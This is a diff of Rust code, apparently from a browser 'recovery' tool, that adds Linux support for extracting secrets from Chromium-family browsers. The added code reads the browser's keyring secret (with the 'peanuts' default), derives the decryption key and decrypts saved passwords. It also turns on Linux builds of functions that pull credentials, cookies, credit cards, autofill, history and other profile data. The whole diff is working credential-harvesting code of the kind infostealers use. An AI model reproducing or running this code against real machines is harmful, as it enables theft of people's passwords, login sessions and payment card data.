@@ -3,7 +3,7 @@ use shared::models::recovery::{Autofill, Cookie, Credential, CreditCard, History
 use super::utils::SqliteTempCopy;
 
 #[cfg(windows)]
-pub fn get_master_key(local_state_path: &str) -> Result<Vec<u8>, anyhow::Error> {
+pub fn get_master_key(_browser_name: &str, local_state_path: &str) -> Result<Vec<u8>, anyhow::Error> {
     use base64::{Engine as _, engine::general_purpose::STANDARD};
     use serde_json::Value;
     use std::fs;
@@ -58,6 +58,36 @@ pub fn get_master_key(local_state_path: &str) -> Result<Vec<u8>, anyhow::Error> 
     Ok(result)
 }
 
+#[cfg(target_os = "linux")]
+pub fn get_master_key(browser_name: &str, _local_state_path: &str) -> Result<Vec<u8>, anyhow::Error> {
+    let secret_name = match browser_name {
+        "Chromium" => "Chromium Safe Storage",
+        "Brave" => "Brave Safe Storage",
+        _ => "Chrome Safe Storage",
+    };
+    
+    let mut key = b"peanuts".to_vec();
+    
+    #[cfg(feature = "linux-secret-service")]
+    {
+        use secret_service::{SecretService, EncryptionType};
+        if let Ok(ss) = SecretService::connect(EncryptionType::Plain) {
+            if let Ok(collection) = ss.get_default_collection() {
+                if let Ok(items) = collection.search_items(&[("application", secret_name)]) {
+                    if !items.is_empty() {
+                        if let Ok(secret) = items[0].get_secret() {
+                            key = secret.to_vec();
+                        }
+                    }
+                }
+            }
+        }
+    }
+    
+    // We just return the password string for Linux, decryption handles PBKDF2 derivation
+    Ok(key)
+}
+
 #[cfg(windows)]
 pub fn decrypt_chromium_password(
     encrypted_value: &[u8],
@@ -91,7 +121,45 @@ pub fn decrypt_chromium_password(
     String::from_utf8(decrypted).map_err(|e| anyhow::anyhow!("UTF8 parse failed: {}", e))
 }
 
-#[cfg(windows)]
+#[cfg(target_os = "linux")]
+pub fn decrypt_chromium_password(
+    encrypted_value: &[u8],
+    master_key: &[u8],
+) -> Result<String, anyhow::Error> {
+    use pbkdf2::pbkdf2;
+    use hmac::Hmac;
+    use sha1::Sha1;
+    use aes::Aes128;
+    use cbc::cipher::{BlockDecryptMut, KeyIvInit};
+
+    if encrypted_value.len() < 3 {
+        return Err(anyhow::anyhow!("Encrypted value too short"));
+    }
+
+    let prefix = &encrypted_value[0..3];
+    if prefix == b"v10" || prefix == b"v11" {
+        let salt = b"saltysalt";
+        let iterations = 1003;
+        let mut key = [0u8; 16];
+        let _ = pbkdf2::<Hmac<Sha1>>(master_key, salt, iterations, &mut key);
+
+        let ciphertext = &encrypted_value[3..];
+        let iv = [0x20u8; 16];
+
+        type Aes128CbcDec = cbc::Decryptor<Aes128>;
+        let mut buf = ciphertext.to_vec();
+        
+        let pt = Aes128CbcDec::new(&key.into(), &iv.into())
+            .decrypt_padded_mut::<cbc::cipher::block_padding::Pkcs7>(&mut buf)
+            .map_err(|e| anyhow::anyhow!("CBC decryption failed: {:?}", e))?;
+
+        return String::from_utf8(pt.to_vec()).map_err(|e| anyhow::anyhow!("UTF8 parse failed: {}", e));
+    }
+    
+    Err(anyhow::anyhow!("Unknown encryption prefix: {:?}", prefix))
+}
+
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_credentials(
     login_data_path: &str,
     master_key: &[u8],
@@ -126,7 +194,7 @@ pub fn extract_chromium_credentials(
     Ok(creds)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_cookies(
     cookies_path: &str,
     master_key: &[u8],
@@ -169,7 +237,7 @@ pub fn extract_chromium_cookies(
     Ok(cookies)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_credit_cards(
     web_data_path: &str,
     master_key: &[u8],
@@ -212,7 +280,7 @@ pub fn extract_chromium_credit_cards(
     Ok(cards)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_autofill(
     web_data_path: &str,
     browser_name: &str,
@@ -242,7 +310,7 @@ pub fn extract_chromium_autofill(
     Ok(autofill)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_history(
     history_path: &str,
     browser_name: &str,
@@ -276,84 +344,108 @@ pub fn extract_chromium_history(
     Ok(history)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn get_chromium_executable_path(browser: &str) -> Option<String> {
-    use winreg::RegKey;
-    use winreg::enums::*;
     use std::path::Path;
+    
+    #[cfg(windows)]
+    {
+        use winreg::RegKey;
+        use winreg::enums::*;
 
-    let key_path = match browser {
-        "Chrome" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\chrome.exe",
-        "Edge" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\msedge.exe",
-        "Brave" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\brave.exe",
-        "Vivaldi" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\vivaldi.exe",
-        "Opera" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\opera.exe",
-        "Opera GX" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\launcher.exe",
-        "Yandex" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\browser.exe",
-        _ => return None,
-    };
+        let key_path = match browser {
+            "Chrome" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\chrome.exe",
+            "Edge" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\msedge.exe",
+            "Brave" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\brave.exe",
+            "Vivaldi" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\vivaldi.exe",
+            "Opera" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\opera.exe",
+            "Opera GX" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\launcher.exe",
+            "Yandex" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\browser.exe",
+            _ => return None,
+        };
 
-    let roots = vec![
-        RegKey::predef(HKEY_CURRENT_USER),
-        RegKey::predef(HKEY_LOCAL_MACHINE),
-    ];
+        let roots = vec![
+            RegKey::predef(HKEY_CURRENT_USER),
+            RegKey::predef(HKEY_LOCAL_MACHINE),
+        ];
 
-    for root in roots {
-        if let Ok(key) = root.open_subkey(key_path)
-            && let Ok(path) = key.get_value::<String, _>("")
-                && Path::new(&path).exists() {
-                    return Some(path);
+        for root in roots {
+            if let Ok(key) = root.open_subkey(key_path)
+                && let Ok(path) = key.get_value::<String, _>("")
+                    && Path::new(&path).exists() {
+                        return Some(path);
+                    }
+        }
+
+        let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
+        let user_profile = std::env::var("USERPROFILE").unwrap_or_default();
+        let mut fallbacks = Vec::new();
+
+        match browser {
+            "Chrome" => {
+                fallbacks.push(format!("{}\\Google\\Chrome\\Application\\chrome.exe", local_appdata));
+                fallbacks.push("C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe".to_string());
+                fallbacks.push("C:\\Program Files (x86)\\Google\\Chrome\\Application\\chrome.exe".to_string());
+            }
+            "Edge" => {
+                fallbacks.push(format!("{}\\Microsoft\\Edge\\Application\\msedge.exe", local_appdata));
+                fallbacks.push("C:\\Program Files\\Microsoft\\Edge\\Application\\msedge.exe".to_string());
+                fallbacks.push("C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe".to_string());
+            }
+            "Brave" => {
+                fallbacks.push(format!("{}\\BraveSoftware\\Brave-Browser\\Application\\brave.exe", local_appdata));
+                fallbacks.push("C:\\Program Files\\BraveSoftware\\Brave-Browser\\Application\\brave.exe".to_string());
+            }
+            "Vivaldi" => {
+                fallbacks.push(format!("{}\\Vivaldi\\Application\\vivaldi.exe", local_appdata));
+                fallbacks.push("C:\\Program Files\\Vivaldi\\Application\\vivaldi.exe".to_string());
+            }
+            "Opera" => {
+                fallbacks.push(format!("{}\\Programs\\Opera\\launcher.exe", local_appdata));
+                fallbacks.push(format!("{}\\Programs\\Opera\\opera.exe", local_appdata));
+                fallbacks.push("C:\\Program Files\\Opera\\launcher.exe".to_string());
+                if !user_profile.is_empty() {
+                    fallbacks.push(format!("{}\\AppData\\Local\\Programs\\Opera\\launcher.exe", user_profile));
                 }
-    }
+            }
+            "Opera GX" => {
+                fallbacks.push(format!("{}\\Programs\\Opera GX\\launcher.exe", local_appdata));
+                fallbacks.push("C:\\Program Files\\Opera GX\\launcher.exe".to_string());
+                if !user_profile.is_empty() {
+                    fallbacks.push(format!("{}\\AppData\\Local\\Programs\\Opera GX\\launcher.exe", user_profile));
+                }
+            }
+            "Yandex" => {
+                fallbacks.push(format!("{}\\Yandex\\YandexBrowser\\Application\\browser.exe", local_appdata));
+                fallbacks.push("C:\\Program Files\\Yandex\\YandexBrowser\\Application\\browser.exe".to_string());
+            }
+            _ => {}
+        }
 
-    let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
-    let user_profile = std::env::var("USERPROFILE").unwrap_or_default();
-    let mut fallbacks = Vec::new();
-
-    match browser {
-        "Chrome" => {
-            fallbacks.push(format!("{}\\Google\\Chrome\\Application\\chrome.exe", local_appdata));
-            fallbacks.push("C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe".to_string());
-            fallbacks.push("C:\\Program Files (x86)\\Google\\Chrome\\Application\\chrome.exe".to_string());
-        }
-        "Edge" => {
-            fallbacks.push(format!("{}\\Microsoft\\Edge\\Application\\msedge.exe", local_appdata));
-            fallbacks.push("C:\\Program Files\\Microsoft\\Edge\\Application\\msedge.exe".to_string());
-            fallbacks.push("C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe".to_string());
-        }
-        "Brave" => {
-            fallbacks.push(format!("{}\\BraveSoftware\\Brave-Browser\\Application\\brave.exe", local_appdata));
-            fallbacks.push("C:\\Program Files\\BraveSoftware\\Brave-Browser\\Application\\brave.exe".to_string());
-        }
-        "Vivaldi" => {
-            fallbacks.push(format!("{}\\Vivaldi\\Application\\vivaldi.exe", local_appdata));
-            fallbacks.push("C:\\Program Files\\Vivaldi\\Application\\vivaldi.exe".to_string());
-        }
-        "Opera" => {
-            fallbacks.push(format!("{}\\Programs\\Opera\\launcher.exe", local_appdata));
-            fallbacks.push(format!("{}\\Programs\\Opera\\opera.exe", local_appdata));
-            fallbacks.push("C:\\Program Files\\Opera\\launcher.exe".to_string());
-            if !user_profile.is_empty() {
-                fallbacks.push(format!("{}\\AppData\\Local\\Programs\\Opera\\launcher.exe", user_profile));
+        for p in fallbacks {
+            if Path::new(&p).exists() {
+                return Some(p);
             }
         }
-        "Opera GX" => {
-            fallbacks.push(format!("{}\\Programs\\Opera GX\\launcher.exe", local_appdata));
-            fallbacks.push("C:\\Program Files\\Opera GX\\launcher.exe".to_string());
-            if !user_profile.is_empty() {
-                fallbacks.push(format!("{}\\AppData\\Local\\Programs\\Opera GX\\launcher.exe", user_profile));
-            }
-        }
-        "Yandex" => {
-            fallbacks.push(format!("{}\\Yandex\\YandexBrowser\\Application\\browser.exe", local_appdata));
-            fallbacks.push("C:\\Program Files\\Yandex\\YandexBrowser\\Application\\browser.exe".to_string());
-        }
-        _ => {}
     }
-
-    for p in fallbacks {
-        if Path::new(&p).exists() {
-            return Some(p);
+    
+    #[cfg(target_os = "linux")]
+    {
+        let fallbacks = match browser {
+            "Chrome" => vec!["/usr/bin/google-chrome", "/usr/bin/google-chrome-stable"],
+            "Chromium" => vec!["/usr/bin/chromium", "/usr/bin/chromium-browser", "/snap/bin/chromium"],
+            "Edge" => vec!["/usr/bin/microsoft-edge", "/usr/bin/microsoft-edge-stable"],
+            "Brave" => vec!["/usr/bin/brave-browser", "/usr/bin/brave"],
+            "Opera" => vec!["/usr/bin/opera"],
+            "Vivaldi" => vec!["/usr/bin/vivaldi", "/usr/bin/vivaldi-stable"],
+            "Yandex" => vec!["/usr/bin/yandex-browser", "/usr/bin/yandex-browser-beta"],
+            _ => vec![],
+        };
+        
+        for p in fallbacks {
+            if Path::new(p).exists() {
+                return Some(p.to_string());
+            }
         }
     }
 
@@ -490,7 +582,7 @@ pub async fn extract_appbound_cookies_cdp(
     Ok(cookies)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_bookmarks(
     bookmarks_path: &str,
     browser_name: &str,
@@ -531,7 +623,7 @@ pub fn extract_chromium_bookmarks(
     Ok(bookmarks)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_downloads(
     history_path: &str,
     browser_name: &str,
@@ -565,7 +657,7 @@ pub fn extract_chromium_downloads(
     Ok(downloads)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_extensions(
     preferences_path: &str,
     browser_name: &str,
@@ -598,7 +690,7 @@ pub fn extract_chromium_extensions(
     Ok(extensions)
 }
 
-#[cfg(windows)]
+#[cfg(any(windows, target_os = "linux"))]
 pub fn extract_chromium_leveldb(
     db_path: &str,
     browser_name: &str,
